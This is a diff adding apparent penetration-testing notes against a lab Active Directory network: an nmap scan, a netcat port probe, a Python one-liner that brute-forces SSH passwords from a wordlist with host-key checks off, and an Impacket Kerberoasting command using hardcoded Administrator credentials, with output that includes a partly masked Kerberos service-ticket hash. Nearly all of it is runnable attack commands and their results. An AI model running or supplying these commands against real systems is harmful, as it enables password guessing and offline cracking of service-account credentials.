@@ -1,0 +1,31 @@
+~ $ nmap -sT -Pn -p 22,88,389,445 192.168.10.20
+Starting Nmap 7.993 ( https://nmap.org ) at 2026-12-05 03:18 +0500
+Nmap scan report for 192.168.10.20
+Host is up.
+
+PORT    STATE    SERVICE
+22/tcp  filtered ssh
+88/tcp  filtered kerberos-sec
+389/tcp filtered ldap
+445/tcp filtered microsoft-ds
+
+Nmap done: 1 IP address (1 host up) scanned in 3.57 seconds
+~ $
+
+nc -zv -w 3 192.168.*.*** 22 88 389 (wanpfsense because ***)
+
+SSH-BRUTEFORCE
+python3 -c 'import subprocess, time; p = [l.strip() for l in open("/data/data/com.termux/files/home/test_pass.txt") if l.strip()] * 2; [subprocess.run(["sh", "-c", f"printf \"%s\n\" \"{pwd}\" | script -qec \"ssh -o PreferredAuthentications=password -o PubkeyAuthentication=no -o StrictHostKeyChecking=no -o ConnectTimeout=2 -p 22 super-user@192.168.*.*** exit\" /dev/null & pid=$!; sleep 2.2; kill -9 $pid 2>/dev/null || true; wait $pid 2>/dev/null || true"], check=False) or time.sleep(0.1) for pwd in p]; print("Done")'
+
+Kerberoasting
+~ $ GetUserSPNs.py -dc-ip 192.168.**.*** -request-user svc_test 'lab.internal/Administrator:password'
+Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
+
+ServicePrincipalName             Name      MemberOf  PasswordLastSet             LastLogon  Delegation
+-------------------------------  --------  --------  --------------------------  ---------  ----------
+MSSQLSvc/dc01.lab.internal:1433  svc_test            2026-12-05 14:24:37.946347  <never>
+
+
+
+[-] CCache file is not found. Skipping...
+$krb5tgs$23$*svc_test$LAB.INTERNAL$lab.internal/svc_test*$4c942b913e1dc4374ee37062ef832b4c$581dde3592803985fa173aa8ca44feb06f8c187a66e19a34399f75b14df75d5497a16972bbb1683ad7bcf51b15afb8178e062997148ae54ad1ce95945f3c7f2880b*****************
